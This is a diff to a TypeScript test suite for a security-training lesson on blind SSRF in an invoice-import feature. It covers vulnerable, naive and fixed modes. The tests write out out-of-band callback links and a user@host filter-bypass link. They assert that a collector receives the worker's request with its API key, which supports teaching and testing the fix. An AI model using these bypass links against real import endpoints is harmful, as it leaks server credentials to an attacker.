@@ -1,6 +1,6 @@
 import { afterEach, beforeEach, test } from "node:test";
 import assert from "node:assert/strict";
-import { a10Base, a10SignIn, closeTraceCursors, collectorLog, demoFences, getPage, inAttacker, partnerLog, postForm, resetA10, traceCursor, ORIGINS } from "./helpers.ts";
+import { a10Base, a10SignIn, closeTraceCursors, collectorLog, demoFences, getPage, partnerLog, postForm, resetA10, traceCursor, ORIGINS } from "./helpers.ts";
 import type { PageResult } from "./helpers.ts";
 
 // ssrf-blind-callback: the invoice import answers "Thanks" whatever the link is and fetches later with
@@ -12,8 +12,7 @@ import type { PageResult } from "./helpers.ts";
 const ID = "ssrf-blind-callback";
 const LESSON = "A10/blind-ssrf/invoice-import.md";
 const FILE = "NV-2026-0042.pdf";
-const MODES = ["vulnerable", "naive", "fixed"] as const;
-type Mode = (typeof MODES)[number];
+type Mode = "vulnerable" | "naive" | "fixed";
 const oob = (mode: Mode) => `http://198.51.100.20:8000/oob/${mode}/${FILE}`;
 const atLink = (mode: Mode) => `http://invoices.ledgerly.example@198.51.100.20:8000/oob/${mode}/${FILE}`;
 const LEDGERLY = `http://invoices.ledgerly.example/nordvik/${FILE}`;
@@ -44,28 +43,19 @@ async function oobLines(mode: Mode, want: number, ms = 5000): Promise<string[]> 
   }
 }
 
-async function fences() {
-  const f = await demoFences(LESSON);
-  assert.equal(f.length, 12, f.join("\n"));
-  const out = { vulnerable: f.slice(0, 3), naive: f.slice(3, 7), fixed: f.slice(7, 12) };
-  for (const mode of MODES) {
-    for (const fence of out[mode]) {
-      for (const other of MODES) if (other !== mode) assert.ok(!fence.includes(`/${other}/`) && !fence.includes(`~/${other}.jar`), `${mode}: ${fence}`);
-      assert.ok(!/\s(-K|--config|--next|-:|--url|--proto)/.test(fence), `no curl option that changes the target: ${fence}`);
-    }
-    assert.ok(out[mode][0]!.includes(`-c ~/${mode}.jar`), out[mode][0]);
-  }
-  return out;
+/** The collector's callbacks page for `mode`, as the Victim pane loads it (the lesson's attacker-web `loot/oob`). */
+async function lootPage(mode: Mode): Promise<string> {
+  const r = await getPage(`${ORIGINS.collector}/loot/oob/${mode}`);
+  assert.equal(r.status, 200, r.text.slice(0, 300));
+  return r.text;
 }
 
-async function run(line: string): Promise<string[]> {
-  const r = await inAttacker([line]);
-  assert.equal(r.code, 0, `${line}\n${r.stdout}${r.stderr}`);
-  return r.stdout.split("\n").map((l) => l.trim()).filter(Boolean);
-}
+/** The page's rows: path, from and the marked Authorization value. */
+const lootRows = (page: string) =>
+  [...page.matchAll(/<tr><td>[^<]*<\/td><td>GET<\/td><td>([^<]*)<\/td><td>([^<]*)<\/td><td><mark>([^<]*)<\/mark><\/td>/g)].map((m) => ({ path: m[1], from: m[2], auth: m[3] }));
 
-test("the lesson's victim fences are Anna's sign-in, then each part's two links and the real invoice", async () => {
-  assert.deepEqual(await demoFences(LESSON, "victim"), ["anna.berg", "midsommar-pole-7", oob("vulnerable"), "anna.berg", "midsommar-pole-7", oob("naive"), atLink("naive"), "anna.berg", "midsommar-pole-7", oob("fixed"), atLink("fixed"), LEDGERLY]);
+test("the lesson's victim fences are Anna's sign-in, then each part's links and the real invoice", async () => {
+  assert.deepEqual(await demoFences(LESSON, "victim"), ["anna.berg", "midsommar-pole-7", oob("vulnerable"), "anna.berg", "midsommar-pole-7", oob("naive"), atLink("naive"), "anna.berg", "midsommar-pole-7", atLink("fixed"), LEDGERLY]);
 });
 
 test("vulnerable: the import answers thanks at once, shows nothing of the fetch, and the collector gets the request with the API key", async () => {
@@ -84,15 +74,14 @@ test("vulnerable: the import answers thanks at once, shows nothing of the fetch,
   assert.doesNotMatch(String(fetchLine["detail"]), /DEMO-LEDGERLY/, "the key is not in the trace");
 });
 
-test("vulnerable: the collector's loot page lists the /oob/ line, and the lesson's fences do the same", async () => {
-  const f = (await fences()).vulnerable;
-  assert.match((await run(f[0]!))[0]!, /^30[23] -> .*\/v\/ssrf-blind-callback\/vulnerable\/invoices\/import$/);
-  assert.deepEqual(await run(f[1]!), [THANKS]);
-  const seen = await run(f[2]!);
-  assert.equal(seen.length, 1, seen.join("\n"));
-  assert.match(seen[0]!, new RegExp(`/oob/vulnerable/${FILE} from=198\\.51\\.100\\.10 .*auth=\\[${KEY}\\]`));
-  const loot = await getPage(`${ORIGINS.collector}/`);
-  assert.match(loot.text, new RegExp(`/oob/vulnerable/${FILE}`));
+test("vulnerable: the callbacks page the lesson opens in the Victim pane has the worker's row, its key marked", async () => {
+  assert.deepEqual(await demoFences(LESSON), [], "no attacker-terminal fence: the proof is in the Victim pane");
+  assert.deepEqual(await demoFences(LESSON, "attacker-web"), ["loot/oob", "loot/oob", "loot/oob"]);
+  assert.equal(answer(await importLink("vulnerable", oob("vulnerable"))), THANKS);
+  assert.equal((await oobLines("vulnerable", 1)).length, 1);
+  const page = await lootPage("vulnerable");
+  assert.match(page, /<h1>Callbacks · vulnerable<\/h1><p>1 callback to \/oob\/vulnerable\/ · newest first<\/p>/);
+  assert.deepEqual(lootRows(page), [{ path: `/oob/vulnerable/${FILE}`, from: "198.51.100.10", auth: KEY }]);
 });
 
 test("naive: the plain link is refused and never arrives; the user@host link starts right and calls out with the key", async () => {
@@ -103,11 +92,9 @@ test("naive: the plain link is refused and never arrives; the user@host link sta
   const lines = await oobLines("naive", 1);
   assert.equal(lines.length, 1, lines.join("\n"));
   assert.match(lines[0]!, new RegExp(`GET /oob/naive/${FILE} from=198\\.51\\.100\\.10 .*auth=\\[${KEY}\\]`));
-  const f = (await fences()).naive;
-  await run(f[0]!);
-  assert.deepEqual(await run(f[1]!), [NAIVE_REFUSAL]);
-  assert.deepEqual(await run(f[2]!), [THANKS]);
-  assert.equal((await run(f[3]!)).filter((l) => l.includes(`/oob/naive/`)).length, 2);
+  const rows = lootRows(await lootPage("naive"));
+  assert.equal(rows.length, 1, "one row: the user@host import; the refused link never arrived");
+  assert.deepEqual(rows[0], { path: `/oob/naive/${FILE}`, from: "198.51.100.10", auth: KEY });
 });
 
 test("fixed: both links are refused at once with one text, and no fixed marker reaches the collector within 5 s", async () => {
@@ -124,11 +111,8 @@ test("fixed: both links are refused at once with one text, and no fixed marker r
   assert.equal(new Set(pages).size, 1, "every refusal is the same page");
   assert.doesNotMatch(pages[0]!, /<input[^>]*type="hidden"|198\.51\.100|DEMO-LEDGERLY/);
   assert.deepEqual(await oobLines("fixed", 1, 5000), []);
-  const f = (await fences()).fixed;
-  await run(f[0]!);
-  assert.deepEqual(await run(f[1]!), [FIXED_REFUSAL]);
-  assert.deepEqual(await run(f[2]!), [FIXED_REFUSAL]);
-  assert.deepEqual(await run(f[3]!), ["0"]);
+  const page = await lootPage("fixed");
+  assert.match(page, /<p>No callbacks for fixed yet\.<\/p>/, "the lesson's callbacks page for Fixed is empty");
 });
 
 test("fixed: Ledgerly receives the import, with the key", async () => {
@@ -144,7 +128,4 @@ test("fixed: Ledgerly receives the import, with the key", async () => {
   assert.equal(imports.length, 1, JSON.stringify(imports));
   assert.equal(imports[0]!["path"], `/nordvik/${FILE}`);
   assert.equal(imports[0]!["authorization"], KEY);
-  const f = (await fences()).fixed;
-  await run(f[0]!);
-  assert.deepEqual(await run(f[4]!), [THANKS]);
 });
